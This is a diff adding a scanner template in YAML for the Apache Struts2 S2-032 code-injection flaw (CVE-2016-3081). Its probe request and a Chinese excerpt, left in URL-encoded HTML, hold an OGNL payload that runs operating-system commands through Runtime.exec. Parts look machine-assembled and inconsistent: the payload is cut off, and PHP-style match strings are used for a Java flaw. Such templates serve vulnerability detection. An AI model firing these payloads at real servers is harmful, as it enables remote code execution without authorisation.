@@ -1,0 +1,71 @@
+Id:
+VulnIde: 'vuln-Tss-4602'
+Name: '（CVE-2016-3081）s2-032'
+CVEId: 'CVE-2016-3081'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/memoindex.action?method:%23_memberAccess%3d@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS,%23res%3d%40org.apache.struts2.ServletActionContext%40getResponse'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      phpinfo()
+      uid=
+      root:x:0:0
+      eval(
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-94'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】（CVE-2016-3081）s2-032
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Ch1 id="282924d9"%3E（CVE-2016-3081）s2-032%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434"%3E一、漏洞简介%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E当启用动态方法调用时，可以传递可用于在服务器端执行任意代码的恶意表达式。method: Action 前缀去调用声明为 public 的函数，只不过在低版本中 Strtus2%3Cbr /%3E
+  不会对 name 方法值做 OGNL 计算，而在高版本中会。%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb"%3E二、漏洞影响%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3EStruts 2.3.20 - Struts Struts 2.3.28（2.3.20.3和2.3.24.3除外）%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90"%3E三、复现过程%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E需要开启动态方法调用%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E使用?method:execute的方式调用execute方法（execute方法是struts2中默认的action调用方法），在method:后面加上我们要执行的ognl表达式即可执行任意代码了%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E光有回显 poc%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ehttp://www.0-sec.org/memoindex.action?method:%23_memberAccess%3d@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS,%23res%3d%40org.apache.struts2.ServletActionContext%40getResponse(),%23res.setCharacterEncoding(%23parameters.encoding%5B0%5D),%23w%3d%23res.getWriter(),%23s%3dnew+java.util.Scanner(@java.lang.Runtime@getRuntime().exec(%23parameters.cmd%5B0%5D).getInputStream()).useDel
+  
+  【判定依据】代码执行回显特征即判定。
+  【语料来源】xsssql（xsssql/aid-4944）
+Solution: |-
+  避免将不可信输入传入 eval/包含/模板引擎，使用白名单路由；升级受影响框架。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=104944
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: （CVE-2016-3081）s2-032
+    Description: |
+      【语料描述】（CVE-2016-3081）s2-032
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Ch1 id="282924d9"%3E（CVE-2016-3081）s2-032%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434"%3E一、漏洞简介%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E当启用动态方法调用时，可以传递可用于在服务器端执行任意代码的恶意表达式。method: Action 前缀去调用声明为 public 的函数，只不过在低版本中 Strtus2%3Cbr /%3E
+      不会对 name 方法值做 OGNL 计算，而在高版本中会。%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb"%3E二、漏洞影响%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3EStruts 2.3.20 - Struts Struts 2.3.28（2.3.20.3和2.3.24.3除外）%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90"%3E三、复现过程%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E需要开启动态方法调用%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E使用?method:execute的方式调用execute方法（execute方法是struts2中默认的action调用方法），在method:后面加上我们要执行的ognl表达式即可执行任意代码了%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E光有回显 poc%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ehttp://www.0-sec.org/memoindex.action?method:%23_memberAccess%3d@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS,%23res%3d%40org.apache.struts2.ServletActionContext%40getResponse(),%23res.setCharacterEncoding(%23parameters.encoding%5B0%5D),%23w%3d%23res.getWriter(),%23s%3dnew+java.util.Scanner(@java.lang.Runtime@getRuntime().exec(%23parameters.cmd%5B0%5D).getInputStream()).useDel
+      
+      【判定依据】代码执行回显特征即判定。
+      【语料来源】xsssql（xsssql/aid-4944）
+    Solution: |
+      避免将不可信输入传入 eval/包含/模板引擎，使用白名单路由；升级受影响框架。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Code Injection (xsssql aid-4944)
+    Description: |
+      [Corpus] Code Injection in the component described by the article (aid-4944). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Avoid feeding untrusted input into eval/include/template engines; use allowlisted routing and upgrade affected frameworks.
+    AffectedProducts: ""
